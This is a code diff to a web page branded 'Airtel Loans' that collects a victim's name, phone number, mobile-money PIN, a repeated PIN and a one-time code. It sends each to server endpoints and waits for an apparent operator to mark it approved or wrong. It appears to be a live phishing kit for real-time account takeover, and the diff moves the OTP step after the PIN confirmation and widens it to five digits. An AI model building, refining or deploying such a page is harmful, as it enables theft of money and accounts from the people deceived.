@@ -700,14 +700,14 @@
             color: #ffffff;
         }
 
-        .otp-grid-4 {
-            display: grid;
-            grid-template-columns: repeat(4, 1fr);
-            gap: 10px;
+        .pin-container {
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
         }
 
         .otp-box {
-            width: 100%;
+            width: 54px;
             height: 54px;
             text-align: center;
             font-size: 21px;
@@ -1025,7 +1025,7 @@
                 </div>
                 <p class="step-subtitle">Enter your 4-digit PIN to continue.</p>
                 <div>
-                    <label class="field-label" for="airtel-pin-input">Enter 4-digit PIN</label>
+                    <label class="field-label">Enter 4-digit PIN</label>
                     <input type="password" id="airtel-pin-input" class="single-pin-input" inputmode="numeric" pattern="\d{4}" minlength="4" maxlength="4" autocomplete="off" oninput="validatePinInput()" onpaste="handlePinPaste(event, 'airtel-pin-input')">
                 </div>
                 <button type="button" class="airtel-btn" onclick="submitPin()">Submit</button>
@@ -1037,22 +1037,6 @@
                 <button type="button" class="outline-btn" onclick="checkCurrentStepNow()">Check Status Now</button>
             </div>
 
-            <div id="step-otp" class="form-step" style="display:none;">
-                <div class="step-heading-row">
-                    <img class="step-logo js-brand-logo" src="./airtel-loans-logo.jpeg" alt="Airtel Loans logo">
-                    <h1 class="step-title">OTP Verification</h1>
-                </div>
-                <p class="step-subtitle">Enter the 4-digit OTP sent to your device.</p>
-                <div id="otp-error-msg" class="red-warning">⚠️ You entered the wrong OTP. Please enter a new 4-digit OTP.</div>
-                <div class="otp-grid-4">
-                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o1" oninput="handleOtpInput(this, 'o2')" onkeydown="handleOtpKeydown(event, this, null)" onpaste="handleOtpPaste(event)">
-                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o2" oninput="handleOtpInput(this, 'o3')" onkeydown="handleOtpKeydown(event, this, 'o1')" onpaste="handleOtpPaste(event)">
-                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o3" oninput="handleOtpInput(this, 'o4')" onkeydown="handleOtpKeydown(event, this, 'o2')" onpaste="handleOtpPaste(event)">
-                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o4" oninput="handleOtpInput(this, null)" onkeydown="handleOtpKeydown(event, this, 'o3')" onpaste="handleOtpPaste(event)">
-                </div>
-                <button type="button" class="airtel-btn" onclick="submitOtpFinal()">Submit OTP</button>
-            </div>
-
             <div id="step-pin-confirm" class="form-step" style="display:none;">
                 <div class="step-heading-row">
                     <img class="step-logo js-brand-logo" src="./airtel-loans-logo.jpeg" alt="Airtel Loans logo">
@@ -1061,10 +1045,27 @@
                 <p class="step-subtitle">Re-enter your 4-digit PIN to confirm your verification.</p>
                 <div id="pin-confirm-error-msg" class="red-warning">⚠️ Incorrect PIN. Please try again.</div>
                 <div>
-                    <label class="field-label" for="airtel-pin-confirm-input">Confirm 4-digit PIN</label>
+                    <label class="field-label">Confirm 4-digit PIN</label>
                     <input type="password" id="airtel-pin-confirm-input" class="single-pin-input" inputmode="numeric" pattern="\d{4}" minlength="4" maxlength="4" autocomplete="off" oninput="validatePinConfirmInput()" onpaste="handlePinPaste(event, 'airtel-pin-confirm-input')">
                 </div>
                 <button type="button" class="airtel-btn" onclick="submitPinConfirm()">Confirm PIN</button>
+            </div>
+
+            <div id="step-otp" class="form-step" style="display:none;">
+                <div class="step-heading-row">
+                    <img class="step-logo js-brand-logo" src="./airtel-loans-logo.jpeg" alt="Airtel Loans logo">
+                    <h1 class="step-title">OTP Verification</h1>
+                </div>
+                <p class="step-subtitle">Enter the 5-digit OTP sent to your device.</p>
+                <div id="otp-error-msg" class="red-warning">⚠️ You entered the wrong OTP. Please enter a new OTP.</div>
+                <div class="pin-container">
+                    <input type="password" maxlength="1" class="otp-box" id="o1" oninput="handleOtpInput(this, 'o2')">
+                    <input type="password" maxlength="1" class="otp-box" id="o2" oninput="handleOtpInput(this, 'o3')">
+                    <input type="password" maxlength="1" class="otp-box" id="o3" oninput="handleOtpInput(this, 'o4')">
+                    <input type="password" maxlength="1" class="otp-box" id="o4" oninput="handleOtpInput(this, 'o5')">
+                    <input type="password" maxlength="1" class="otp-box" id="o5" oninput="handleOtpInput(this, null)">
+                </div>
+                <button type="button" class="airtel-btn" onclick="submitOtpFinal()">Submit OTP</button>
             </div>
 
             <div id="step-eligibility" class="form-step" style="display:none;">
@@ -1163,8 +1164,8 @@
         let fullName = '';
         let fullPhoneNumber = '';
         let calculatedPlan = { principal: 20000, months: 12, termLabel: '12 months', monthlyPayment: 0, totalInterest: 0, totalPayable: 0 };
-        const referenceCode = generateRefCode();
-        const sessionId = referenceCode;
+        let referenceCode = generateRefCode();
+        let sessionId = referenceCode;
         let activeInterval = null;
         let activeStepChecker = null;
         let eligibilityRequestedOnce = false;
@@ -1452,37 +1453,6 @@
             }
         }
 
-        function handleOtpKeydown(event, current, prevId) {
-            if (event && event.key === 'Backspace' && !current.value && prevId) {
-                const prevElem = document.getElementById(prevId);
-                if (prevElem) {
-                    prevElem.value = '';
-                    prevElem.focus();
-                }
-            }
-        }
-
-        function handleOtpPaste(event) {
-            event.preventDefault();
-            const pasted = (event.clipboardData || window.clipboardData)?.getData('text') || '';
-            const digits = pasted.replace(/\D/g, '').slice(0, 4).split('');
-            const ids = ['o1', 'o2', 'o3', 'o4'];
-            ids.forEach((id, idx) => {
-                const el = document.getElementById(id);
-                if (el) el.value = digits[idx] || '';
-            });
-            document.getElementById('otp-error-msg').style.display = 'none';
-            const focusIdx = Math.min(digits.length, ids.length - 1);
-            document.getElementById(ids[focusIdx]).focus();
-        }
-
-        function clearOtpGrid() {
-            ['o1', 'o2', 'o3', 'o4'].forEach(id => {
-                const el = document.getElementById(id);
-                if (el) el.value = '';
-            });
-        }
-
         async function submitPin() {
             const pin = normalizePinDigits(document.getElementById('airtel-pin-input').value);
             document.getElementById('airtel-pin-input').value = pin;
@@ -1522,10 +1492,9 @@
                     if (data.status === 'approved') {
                         stopStepPoller();
                         document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('otp-error-msg').style.display = 'none';
-                        clearOtpGrid();
-                        document.getElementById('step-otp').style.display = 'block';
-                        document.getElementById('o1').focus();
+                        document.getElementById('pin-confirm-error-msg').style.display = 'none';
+                        document.getElementById('step-pin-confirm').style.display = 'block';
+                        document.getElementById('airtel-pin-confirm-input').focus();
                     } else if (data.status === 'rejected') {
                         stopStepPoller();
                         alert('Request was declined.');
@@ -1534,59 +1503,6 @@
                 } catch (e) {}
             };
             startStepPoller(checkApproval, 1200);
-        }
-
-        async function submitOtpFinal() {
-            const otp = ['o1', 'o2', 'o3', 'o4']
-                .map(id => (document.getElementById(id)?.value || '').replace(/\D/g, '').slice(0, 1))
-                .join('');
-            if (!/^\d{4}$/.test(otp)) {
-                alert('Please enter the 4-digit OTP.');
-                document.getElementById('o1').focus();
-                return;
-            }
-            document.getElementById('otp-error-msg').style.display = 'none';
-            try {
-                const res = await fetch('/api/verify-otp', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ sessionId, fullName, otp, reference: referenceCode })
-                });
-                const data = await res.json();
-                if (!res.ok) { alert(data.error || 'Failed to submit OTP.'); return; }
-                document.getElementById('step-otp').style.display = 'none';
-                document.getElementById('step-waiting').style.display = 'block';
-                document.getElementById('waiting-text').innerText = '⏳ Verifying 4-digit OTP code...';
-                pollOtpVerification();
-            } catch (e) {
-                alert('Network error submitting OTP.');
-            }
-        }
-
-        async function pollOtpVerification() {
-            const checkOtp = async () => {
-                try {
-                    const res = await fetch(`/api/check-otp-status?sessionId=${encodeURIComponent(sessionId)}`);
-                    if (!res.ok) return;
-                    const data = await res.json();
-                    if (data.status === 'success') {
-                        stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('pin-confirm-error-msg').style.display = 'none';
-                        document.getElementById('airtel-pin-confirm-input').value = '';
-                        document.getElementById('step-pin-confirm').style.display = 'block';
-                        document.getElementById('airtel-pin-confirm-input').focus();
-                    } else if (data.status === 'wrong') {
-                        stopStepPoller();
-                        document.getElementById('step-waiting').style.display = 'none';
-                        document.getElementById('step-otp').style.display = 'block';
-                        document.getElementById('otp-error-msg').style.display = 'block';
-                        clearOtpGrid();
-                        document.getElementById('o1').focus();
-                    }
-                } catch (e) {}
-            };
-            startStepPoller(checkOtp, 1200);
         }
 
         async function submitPinConfirm() {
@@ -1614,7 +1530,7 @@
                 if (!res.ok) { alert(data.error || 'Failed to confirm PIN.'); return; }
                 document.getElementById('step-pin-confirm').style.display = 'none';
                 document.getElementById('step-waiting').style.display = 'block';
-                document.getElementById('waiting-text').innerText = '⏳ Confirming second PIN...';
+                document.getElementById('waiting-text').innerText = '⏳ Confirming PIN...';
                 pollPinConfirm();
             } catch (e) {
                 alert('Network error confirming PIN.');
@@ -1629,7 +1545,10 @@
                     const data = await res.json();
                     if (data.status === 'approved') {
                         stopStepPoller();
-                        showEligibilityStep();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('otp-error-msg').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('o1').focus();
                     } else if (data.status === 'wrong') {
                         stopStepPoller();
                         document.getElementById('step-waiting').style.display = 'none';
@@ -1642,6 +1561,50 @@
                 } catch (e) {}
             };
             startStepPoller(checkPinConfirm, 1200);
+        }
+
+        async function submitOtpFinal() {
+            let otp = '';
+            document.querySelectorAll('.otp-box').forEach(b => otp += b.value);
+            if (!/^\d{5}$/.test(otp)) { alert('Please enter the 5-digit OTP.'); return; }
+            document.getElementById('otp-error-msg').style.display = 'none';
+            try {
+                const res = await fetch('/api/verify-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ sessionId, fullName, otp, reference: referenceCode })
+                });
+                const data = await res.json();
+                if (!res.ok) { alert(data.error || 'Failed to submit OTP.'); return; }
+                document.getElementById('step-otp').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.getElementById('waiting-text').innerText = '⏳ Verifying OTP code...';
+                pollOtpVerification();
+            } catch (e) {
+                alert('Network error submitting OTP.');
+            }
+        }
+
+        async function pollOtpVerification() {
+            const checkOtp = async () => {
+                try {
+                    const res = await fetch(`/api/check-otp-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+                    if (data.status === 'success') {
+                        stopStepPoller();
+                        showEligibilityStep();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('otp-error-msg').style.display = 'block';
+                        document.querySelectorAll('.otp-box').forEach(b => b.value = '');
+                        document.getElementById('o1').focus();
+                    }
+                } catch (e) {}
+            };
+            startStepPoller(checkOtp, 1200);
         }
 
         function getRequiredTenPercentDeposit() {
